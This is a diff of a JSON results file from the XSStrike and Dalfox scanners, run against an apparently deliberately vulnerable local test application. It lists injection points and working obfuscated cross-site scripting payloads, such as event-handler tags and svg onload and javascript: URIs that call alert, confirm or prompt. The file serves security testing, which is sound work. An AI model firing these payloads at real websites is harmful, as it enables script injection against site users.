@@ -1,147 +1,10 @@
 [
   {
-    "injection_point": "http://localhost:7000/xss/reflect/js3",
-    "base_url": "http://localhost:7000/xss/reflect/js3",
-    "path": "/xss/reflect/js3",
-    "parameter": "in",
-    "best_payload": "<DETaILs%0doNToGgle%0d=%0dconfirm()%0dx>",
-    "severity": "Unknown",
-    "type": "",
-    "confidence": 10,
-    "source": "XSStrike",
-    "evidence": "",
-    "cwe": "",
-    "method": "GET",
-    "total_payloads": 1,
-    "sources": [
-      "XSStrike"
-    ],
-    "score": 45,
-    "all_payloads": [
-      "<DETaILs%0doNToGgle%0d=%0dconfirm()%0dx>"
-    ]
-  },
-  {
-    "injection_point": "http://localhost:7000/xss/reflect/full1?in=",
-    "base_url": "http://localhost:7000/xss/reflect/full1",
-    "path": "/xss/reflect/full1",
-    "parameter": "in",
-    "best_payload": "\"><svg/OnLoad=\"`${prompt``}`\" class=dalfox>",
-    "severity": "High",
-    "type": "V",
-    "confidence": 0,
-    "source": "Dalfox",
-    "evidence": "6 line:  &quot; is: change_me\"><svg/OnLoad=\"`${prompt``}`\" class=dalfox>",
-    "cwe": "CWE-79",
-    "method": "GET",
-    "total_payloads": 5,
-    "sources": [
-      "XSStrike",
-      "Dalfox"
-    ],
-    "score": 190,
-    "all_payloads": [
-      "\"><svg/OnLoad=\"`${prompt``}`\" class=dalfox>",
-      "'\"><img/src/onerror=.1|alert``>",
-      "'><a href=javas&#99;ript:alert(1)/class=dalfox>click",
-      "\">asd",
-      "<a%0aoNMOUSeoveR+=+(prompt)``%0dx>v3dm0s"
-    ]
-  },
-  {
-    "injection_point": "http://localhost:7000/xss/reflect/textarea2",
-    "base_url": "http://localhost:7000/xss/reflect/textarea2",
-    "path": "/xss/reflect/textarea2",
-    "parameter": "in",
-    "best_payload": "<A/+/oNMoUseoveR%09=%09confirm()%0dx>v3dm0s",
-    "severity": "Unknown",
-    "type": "",
-    "confidence": 10,
-    "source": "XSStrike",
-    "evidence": "",
-    "cwe": "",
-    "method": "GET",
-    "total_payloads": 1,
-    "sources": [
-      "XSStrike"
-    ],
-    "score": 45,
-    "all_payloads": [
-      "<A/+/oNMoUseoveR%09=%09confirm()%0dx>v3dm0s"
-    ]
-  },
-  {
-    "injection_point": "http://localhost:7000/xss/reflect/textarea1",
-    "base_url": "http://localhost:7000/xss/reflect/textarea1",
-    "path": "/xss/reflect/textarea1",
-    "parameter": "in",
-    "best_payload": "<DEtaIlS%0aontogGLE%0a=%0a[8].find(confirm)>",
-    "severity": "Unknown",
-    "type": "",
-    "confidence": 10,
-    "source": "XSStrike",
-    "evidence": "",
-    "cwe": "",
-    "method": "GET",
-    "total_payloads": 1,
-    "sources": [
-      "XSStrike"
-    ],
-    "score": 25,
-    "all_payloads": [
-      "<DEtaIlS%0aontogGLE%0a=%0a[8].find(confirm)>"
-    ]
-  },
-  {
-    "injection_point": "http://localhost:7000/xss/reflect/js_script_close",
-    "base_url": "http://localhost:7000/xss/reflect/js_script_close",
-    "path": "/xss/reflect/js_script_close",
-    "parameter": "in",
-    "best_payload": "<DeTAils%0donPOiNtEreNtER%09=%09confirm()//",
-    "severity": "Unknown",
-    "type": "",
-    "confidence": 10,
-    "source": "XSStrike",
-    "evidence": "",
-    "cwe": "",
-    "method": "GET",
-    "total_payloads": 1,
-    "sources": [
-      "XSStrike"
-    ],
-    "score": 45,
-    "all_payloads": [
-      "<DeTAils%0donPOiNtEreNtER%09=%09confirm()//"
-    ]
-  },
-  {
-    "injection_point": "http://localhost:7000/xss/reflect/js3_notags",
-    "base_url": "http://localhost:7000/xss/reflect/js3_notags",
-    "path": "/xss/reflect/js3_notags",
-    "parameter": "in",
-    "best_payload": "<d3v/+/ONmOuseOVER%09=%09(confirm)()%0dx>v3dm0s",
-    "severity": "Unknown",
-    "type": "",
-    "confidence": 10,
-    "source": "XSStrike",
-    "evidence": "",
-    "cwe": "",
-    "method": "GET",
-    "total_payloads": 1,
-    "sources": [
-      "XSStrike"
-    ],
-    "score": 25,
-    "all_payloads": [
-      "<d3v/+/ONmOuseOVER%09=%09(confirm)()%0dx>v3dm0s"
-    ]
-  },
-  {
-    "injection_point": "http://localhost:7000/xss/reflect/js4_dq",
-    "base_url": "http://localhost:7000/xss/reflect/js4_dq",
+    "injection_point": "http://localhost:9090/xss/reflect/js4_dq",
+    "base_url": "http://localhost:9090/xss/reflect/js4_dq",
     "path": "/xss/reflect/js4_dq",
     "parameter": "in",
-    "best_payload": "<d3v%09OnmOUSEOVeR%0a=%0aconfirm()>v3dm0s",
+    "best_payload": "<D3v%0aoNPoInteReNteR%09=%09confirm()%0dx>v3dm0s",
     "severity": "Unknown",
     "type": "",
     "confidence": 10,
@@ -155,88 +18,103 @@
     ],
     "score": 45,
     "all_payloads": [
-      "<d3v%09OnmOUSEOVeR%0a=%0aconfirm()>v3dm0s"
+      "<D3v%0aoNPoInteReNteR%09=%09confirm()%0dx>v3dm0s"
     ]
   },
   {
-    "injection_point": "http://localhost:7000/xss/reflect/onmouseover_unquoted?in=",
-    "base_url": "http://localhost:7000/xss/reflect/onmouseover_unquoted",
-    "path": "/xss/reflect/onmouseover_unquoted",
+    "injection_point": "http://localhost:9090/xss/reflect/js_script_close",
+    "base_url": "http://localhost:9090/xss/reflect/js_script_close",
+    "path": "/xss/reflect/js_script_close",
     "parameter": "in",
-    "best_payload": "'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
-    "severity": "High",
-    "type": "V",
-    "confidence": 0,
-    "source": "Dalfox",
+    "best_payload": "<D3v/+/oNPointERentER%0d=%0d[8].find(confirm)%0dx>v3dm0s",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
     "evidence": "",
-    "cwe": "CWE-79",
+    "cwe": "",
     "method": "GET",
-    "total_payloads": 2,
+    "total_payloads": 1,
     "sources": [
-      "XSStrike",
-      "Dalfox"
+      "XSStrike"
     ],
-    "score": 165,
+    "score": 20,
     "all_payloads": [
-      "'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
-      "><D3v%0dOnpOINteRenTEr%0d=%0d(prompt)``>v3dm0s"
+      "<D3v/+/oNPointERentER%0d=%0d[8].find(confirm)%0dx>v3dm0s"
     ]
   },
   {
-    "injection_point": "http://localhost:7000/xss/reflect/onmouseover?in=",
-    "base_url": "http://localhost:7000/xss/reflect/onmouseover",
-    "path": "/xss/reflect/onmouseover",
-    "parameter": "in",
-    "best_payload": "'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
-    "severity": "High",
-    "type": "V",
-    "confidence": 0,
-    "source": "Dalfox",
-    "evidence": "7 line:  put value=\"changeme4'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#",
-    "cwe": "CWE-79",
-    "method": "GET",
-    "total_payloads": 3,
-    "sources": [
-      "XSStrike",
-      "Dalfox"
-    ],
-    "score": 165,
-    "all_payloads": [
-      "'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
-      "\">asd",
-      "\"><D3V%0aonMOuseoVeR+=+[8].find(confirm)%0dx>v3dm0s"
-    ]
-  },
-  {
-    "injection_point": "http://localhost:7000/xss/reflect/onmouseover_div_unquoted?in=",
-    "base_url": "http://localhost:7000/xss/reflect/onmouseover_div_unquoted",
+    "injection_point": "http://localhost:9090/xss/reflect/onmouseover_div_unquoted",
+    "base_url": "http://localhost:9090/xss/reflect/onmouseover_div_unquoted",
     "path": "/xss/reflect/onmouseover_div_unquoted",
     "parameter": "in",
-    "best_payload": "'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
-    "severity": "High",
-    "type": "V",
-    "confidence": 0,
-    "source": "Dalfox",
+    "best_payload": "><d3v/+/oNpointerenTer+=+a=prompt,a()%0dx>v3dm0s",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 9,
+    "source": "XSStrike",
     "evidence": "",
-    "cwe": "CWE-79",
+    "cwe": "",
     "method": "GET",
-    "total_payloads": 2,
+    "total_payloads": 1,
     "sources": [
-      "XSStrike",
-      "Dalfox"
+      "XSStrike"
     ],
-    "score": 165,
+    "score": 24,
     "all_payloads": [
-      "'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
-      "><a%09onPointErEnTER%0a=%0aconfirm()>v3dm0s"
+      "><d3v/+/oNpointerenTer+=+a=prompt,a()%0dx>v3dm0s"
     ]
   },
   {
-    "injection_point": "http://localhost:7000/xss/reflect/basic_in_tag",
-    "base_url": "http://localhost:7000/xss/reflect/basic_in_tag",
+    "injection_point": "http://localhost:9090/xss/reflect/onmouseover",
+    "base_url": "http://localhost:9090/xss/reflect/onmouseover",
+    "path": "/xss/reflect/onmouseover",
+    "parameter": "in",
+    "best_payload": "\"><d3V%0dOnpoinTerEntER%09=%09confirm()>v3dm0s",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 9,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 44,
+    "all_payloads": [
+      "\"><d3V%0dOnpoinTerEntER%09=%09confirm()>v3dm0s"
+    ]
+  },
+  {
+    "injection_point": "http://localhost:9090/xss/reflect/onmouseover_unquoted",
+    "base_url": "http://localhost:9090/xss/reflect/onmouseover_unquoted",
+    "path": "/xss/reflect/onmouseover_unquoted",
+    "parameter": "in",
+    "best_payload": "><D3v%0dOnPOinTereNTEr%0a=%0aa=prompt,a()%0dx>v3dm0s",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 9,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 19,
+    "all_payloads": [
+      "><D3v%0dOnPOinTereNTEr%0a=%0aa=prompt,a()%0dx>v3dm0s"
+    ]
+  },
+  {
+    "injection_point": "http://localhost:9090/xss/reflect/basic_in_tag",
+    "base_url": "http://localhost:9090/xss/reflect/basic_in_tag",
     "path": "/xss/reflect/basic_in_tag",
     "parameter": "in",
-    "best_payload": "<D3v/+/OnmOUseoVEr%0d=%0d(prompt)``%0dx>v3dm0s",
+    "best_payload": "<HtML/+/oNPoiNtErENTer%0a=%0a(confirm)()>",
     "severity": "Unknown",
     "type": "",
     "confidence": 10,
@@ -250,77 +128,139 @@
     ],
     "score": 25,
     "all_payloads": [
-      "<D3v/+/OnmOUseoVEr%0d=%0d(prompt)``%0dx>v3dm0s"
+      "<HtML/+/oNPoiNtErENTer%0a=%0a(confirm)()>"
     ]
   },
   {
-    "injection_point": "http://localhost:7000/xss/dom/domwrite?in=",
-    "base_url": "http://localhost:7000/xss/dom/domwrite",
-    "path": "/xss/dom/domwrite",
-    "parameter": "",
-    "best_payload": "",
-    "severity": "High",
-    "type": "V",
-    "confidence": 0,
-    "source": "Dalfox",
+    "injection_point": "http://localhost:9090/xss/reflect/textarea1",
+    "base_url": "http://localhost:9090/xss/reflect/textarea1",
+    "path": "/xss/reflect/textarea1",
+    "parameter": "in",
+    "best_payload": "<D3v/+/ONMOuSEOver%09=%09a=prompt,a()>v3dm0s",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
     "evidence": "",
-    "cwe": "CWE-79",
-    "method": "GET",
-    "total_payloads": 2,
-    "sources": [
-      "Dalfox"
-    ],
-    "score": 160,
-    "all_payloads": [
-      "",
-      ""
-    ]
-  },
-  {
-    "injection_point": "http://localhost:7000/xss/reflect/basic?in=",
-    "base_url": "http://localhost:7000/xss/reflect/basic",
-    "path": "/xss/reflect/basic",
-    "parameter": "in",
-    "best_payload": "\"><SvG/onload=alert(1) id=dalfox>",
-    "severity": "High",
-    "type": "V",
-    "confidence": 0,
-    "source": "Dalfox",
-    "evidence": "1 line:  2change\"><SvG/onload=alert(1) id=dalfox>",
-    "cwe": "CWE-79",
-    "method": "GET",
-    "total_payloads": 4,
-    "sources": [
-      "Dalfox"
-    ],
-    "score": 190,
-    "all_payloads": [
-      "\"><SvG/onload=alert(1) id=dalfox>",
-      "'\"><img/src/onerror=.1|alert``>",
-      "\"><iFrAme/src=jaVascRipt:alert(1)></iFramE>",
-      "\"><a href=javas&#99;ript:alert(1)/class=dalfox>click"
-    ]
-  },
-  {
-    "injection_point": "http://localhost:7000/xss/reflect/doubq1?in=",
-    "base_url": "http://localhost:7000/xss/reflect/doubq1",
-    "path": "/xss/reflect/doubq1",
-    "parameter": "in",
-    "best_payload": "\"><SvG/onload=alert(1) id=dalfox>",
-    "severity": "High",
-    "type": "V",
-    "confidence": 0,
-    "source": "Dalfox",
-    "evidence": "6 line:  quot; is: change_me2\"><SvG/onload=alert(1) id=dalfox>",
-    "cwe": "CWE-79",
+    "cwe": "",
     "method": "GET",
     "total_payloads": 1,
     "sources": [
-      "Dalfox"
+      "XSStrike"
     ],
-    "score": 190,
+    "score": 25,
     "all_payloads": [
-      "\"><SvG/onload=alert(1) id=dalfox>"
+      "<D3v/+/ONMOuSEOver%09=%09a=prompt,a()>v3dm0s"
+    ]
+  },
+  {
+    "injection_point": "http://localhost:9090/xss/reflect/doubq1",
+    "base_url": "http://localhost:9090/xss/reflect/doubq1",
+    "path": "/xss/reflect/doubq1",
+    "parameter": "in",
+    "best_payload": "<D3V%09ONpoiNTereNTeR+=+[8].find(confirm)%0dx>v3dm0s",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 20,
+    "all_payloads": [
+      "<D3V%09ONpoiNTereNTeR+=+[8].find(confirm)%0dx>v3dm0s"
+    ]
+  },
+  {
+    "injection_point": "http://localhost:9090/xss/reflect/rs1",
+    "base_url": "http://localhost:9090/xss/reflect/rs1",
+    "path": "/xss/reflect/rs1",
+    "parameter": "in",
+    "best_payload": "<hTml%09OnPOInTErEnTEr%09=%09confirm()%0dx//",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 45,
+    "all_payloads": [
+      "<hTml%09OnPOInTErEnTEr%09=%09confirm()%0dx//"
+    ]
+  },
+  {
+    "injection_point": "http://localhost:9090/xss/reflect/js3",
+    "base_url": "http://localhost:9090/xss/reflect/js3",
+    "path": "/xss/reflect/js3",
+    "parameter": "in",
+    "best_payload": "<deTaILs%0dONPOinterEnteR+=+confirm()>",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 45,
+    "all_payloads": [
+      "<deTaILs%0dONPOinterEnteR+=+confirm()>"
+    ]
+  },
+  {
+    "injection_point": "http://localhost:9090/xss/reflect/js3_notags",
+    "base_url": "http://localhost:9090/xss/reflect/js3_notags",
+    "path": "/xss/reflect/js3_notags",
+    "parameter": "in",
+    "best_payload": "<a%0aoNPOIntErEnTER%0a=%0a(prompt)``>v3dm0s",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 25,
+    "all_payloads": [
+      "<a%0aoNPOIntErEnTER%0a=%0a(prompt)``>v3dm0s"
+    ]
+  },
+  {
+    "injection_point": "http://localhost:9090/xss/reflect/js6_sq",
+    "base_url": "http://localhost:9090/xss/reflect/js6_sq",
+    "path": "/xss/reflect/js6_sq",
+    "parameter": "in",
+    "best_payload": "<d3v%09OnMoUSEOVer%0d=%0dconfirm()%0dx>v3dm0s",
+    "severity": "Unknown",
+    "type": "",
+    "confidence": 10,
+    "source": "XSStrike",
+    "evidence": "",
+    "cwe": "",
+    "method": "GET",
+    "total_payloads": 1,
+    "sources": [
+      "XSStrike"
+    ],
+    "score": 45,
+    "all_payloads": [
+      "<d3v%09OnMoUSEOVer%0d=%0dconfirm()%0dx>v3dm0s"
     ]
   }
 ]
